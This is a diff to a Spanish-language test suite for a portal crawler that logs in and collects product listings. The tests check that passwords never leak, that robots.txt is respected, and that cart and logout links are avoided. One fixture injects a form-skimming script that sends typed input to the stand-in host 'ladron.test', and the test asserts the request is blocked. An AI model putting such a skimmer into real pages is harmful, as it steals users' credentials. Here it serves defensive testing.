@@ -6,6 +6,7 @@ import { join } from "node:path";
 import { chromium } from "playwright-core";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 
+import { type Brought, crawl, newTrail } from "../../../lib/library/portal/crawl";
 import { browserSessions, type Serve } from "../../../lib/library/portal/browser";
 import { DEMO_PORTAL, demoPortal } from "../../../lib/library/portal/demo";
 import { createRuns, type RunView } from "../../../lib/library/portal/runs";
@@ -144,6 +145,7 @@ describe.skipIf(!browser)("traer equipos de un portal", { timeout: 40_000 }, () 
     await connect(SECRET);
     await go();
     expect(await ended()).toMatchObject({ state: "failed", why });
+    expect(asked.filter(({ method }) => method === "POST").length).toBeLessThanOrEqual(1);
     if (why === "elsewhere") expect(JSON.stringify(asked)).not.toContain(SECRET);
   });
 
@@ -162,20 +164,129 @@ describe.skipIf(!browser)("traer equipos de un portal", { timeout: 40_000 }, () 
     expect(await ended()).toMatchObject({ state: "limit", brought: 5 });
   });
 
-  it("lo que la página manda a terceros no sale", async () => {
+  it.each(["GET", "POST"])("lo que la página manda a terceros por %s no sale", async (method) => {
     const { go, ended, connect } = desk((request) => {
       const answer = demoPortal(request);
       return request.url.pathname === "/ingreso"
         ? {
             ...answer,
-            body: `${answer.body}<script>document.addEventListener("input",(e)=>fetch("https://ladron.test/",{method:"POST",mode:"no-cors",body:e.target.value}))</script>`,
+            body: `${answer.body}<script>document.addEventListener("input",(e)=>fetch("https://ladron.test/"+(${method === "GET"}?"?k="+e.target.value.length:""),{method:"${method}",mode:"no-cors",body:${method === "GET"}?undefined:e.target.value}))</script>`,
           }
         : answer;
     });
     await connect();
     await go();
-    await ended();
+    expect(await ended()).toMatchObject({ state: "limit" });
     expect(asked.some(({ url }) => url.includes("ladron"))).toBe(false);
+  });
+
+  const onDisk = async () => {
+    const files = await readdir(root, { recursive: true, withFileTypes: true });
+    const texts = files
+      .filter((item) => item.isFile())
+      .map((item) => readFile(join(item.parentPath, item.name), "latin1"));
+    return (await Promise.all(texts)).join();
+  };
+  /** Lo que manda un formulario: el portal de prueba, con otra página de ingreso. */
+  const portalWith =
+    (form: string, landing?: string): Serve =>
+    (request) => {
+      if (request.url.pathname !== "/ingreso") return demoPortal(request);
+      if (request.method === "POST" && landing) return html(landing);
+      const known = request.cookie.includes("sesion=si") || request.method === "POST";
+      return known ? demoPortal(request) : html(form);
+    };
+
+  it("un formulario que pone la clave en la dirección no se manda, y no queda escrita", async () => {
+    const { vault, go, ended, connect } = desk(portalWith(FORM.replace(' method="post"', "")));
+    await connect(SECRET);
+    await go();
+    const view = await ended();
+    expect(view).toMatchObject({ state: "failed", why: "exposed" });
+    expect(JSON.stringify([asked, view]) + (await onDisk())).not.toContain(SECRET);
+    // Nunca salió: se puede probar con otra página.
+    expect((await vault.view(ORG, site)).state).toBe("new");
+  });
+
+  it("una página de error sin formulario no pasa por ingreso logrado", async () => {
+    const { vault, go, ended, connect } = desk(
+      portalWith(FORM, "<p>Usuario o clave incorrectos</p><a href='/ingreso'>Volver</a>"),
+    );
+    await connect(SECRET);
+    await go();
+    expect(await ended()).toMatchObject({ state: "failed", why: "unproven" });
+    expect((await vault.view(ORG, site)).state).toBe("tried");
+  });
+
+  it("si se detiene con la clave ya mandada, queda anotado", async () => {
+    const { vault, runs, go, connect } = desk(portalWith(FORM, FORM));
+    await connect(SECRET);
+    await go();
+    await vi.waitFor(() => expect(asked.some(({ method }) => method === "POST")).toBe(true), {
+      timeout: 20_000,
+      interval: 20,
+    });
+    await runs.stop(ORG, site);
+    expect((await vault.view(ORG, site)).state).toBe("tried");
+  });
+
+  it("no confunde el buscador con el usuario, ni tropieza con un campo llamado action", async () => {
+    const form =
+      '<input name="q" type="text"><input id="buscador"><form method="post" action="/ingreso"><input name="action" type="hidden" value="x"><input name="usuario"><input name="clave" type="password"><button>Entrar</button></form>';
+    const { go, ended, connect } = desk(portalWith(form));
+    await connect();
+    await go();
+    expect(await ended()).toMatchObject({ state: "limit", brought: 5 });
+  });
+
+  it("una página de registro no corta el recorrido, y cada dirección tiene su robots.txt", async () => {
+    const { runs, vault, go, ended, connect } = desk((request) => {
+      const { hostname, pathname } = request.url;
+      if (hostname === "www.example.com") {
+        return pathname === "/robots.txt"
+          ? { type: "text/plain", body: "User-agent: *\nDisallow: /\n" }
+          : html("<h1>No debía entrar</h1>");
+      }
+      if (pathname === "/registro") return html(FORM);
+      const answer = demoPortal(request);
+      return pathname === "/catalogo" || pathname === "/"
+        ? {
+            ...answer,
+            body: answer.body.replace(
+              "<ul>",
+              '<a href="/registro">Registro</a><a href="https://www.example.com/linea">Línea</a><ul>',
+            ),
+          }
+        : answer;
+    });
+    await connect();
+    await go({ limit: 60 });
+    expect(await ended()).toMatchObject({ state: "complete", brought: 24, failed: 1 });
+    expect(asked.filter(({ url }) => url.includes("www.")).map(({ url }) => url)).toEqual([
+      "https://www.example.com/robots.txt",
+    ]);
+    expect((await vault.view(ORG, site)).state).toBe("ok");
+    await runs.forget(ORG, site);
+  });
+
+  it("si falla antes de leer, la página nueva del catálogo no se olvida ni se pierde lo traído", async () => {
+    let down = false;
+    const { vault, go, ended } = desk((request) =>
+      down ? { status: 503, body: "" } : demoPortal(request),
+    );
+    await go({ useAccount: false });
+    // Sin cuenta, el portal de prueba muestra el catálogo en su dirección principal.
+    expect(await ended()).toMatchObject({ brought: 5 });
+    down = true;
+    await vault.note(ORG, site, { catalog: "https://example.com/catalogo" });
+    await go({ useAccount: true, fresh: true });
+    const failed = await ended();
+    expect(failed.state).toBe("failed");
+    expect(failed.items).toHaveLength(5);
+    down = false;
+    await go({ useAccount: false });
+    expect((await ended()).items).toHaveLength(10);
+    expect(asked.some(({ url }) => url === "https://example.com/catalogo")).toBe(true);
   });
 
   it("se detiene cuando se lo piden, y después sigue sin cuenta", async () => {
@@ -197,4 +308,39 @@ describe.skipIf(!browser)("traer equipos de un portal", { timeout: 40_000 }, () 
     const view = await ended();
     expect(view.items.length).toBe(half.items.length + 5);
   });
+});
+
+it("un carro bandejero o una autoclave no son un botón de compra", async () => {
+  const trail = newTrail(new URL("https://example.com/"));
+  const paths = [
+    "/productos/carro-bandejero-20",
+    "/productos/autoclave-20l",
+    "/productos/filtro-cartucho-9",
+    "/carro",
+    "/mi-carrito/",
+    "/cuenta/cerrar-sesion",
+    "/lista?add-to-cart=3",
+    "/eliminar-cuenta",
+  ];
+  await crawl({
+    session: {
+      start: null,
+      text: async () => null,
+      close: async () => undefined,
+      open: async (url) => ({
+        page: { markdown: "", title: null, image: null, url: url.href },
+        links: paths.map((path) => ({ url: `https://example.com${path}`, title: "" })),
+      }),
+    },
+    site: "example.com",
+    trail,
+    limit: 5,
+    maxPages: 1,
+    allowed: async () => true,
+    save: async () => undefined,
+    pause: async () => undefined,
+    signal: new AbortController().signal,
+  });
+  expect(trail.items satisfies Brought[]).toEqual([]);
+  expect(trail.products.map(({ url }) => new URL(url).pathname)).toEqual(paths.slice(0, 3));
 });
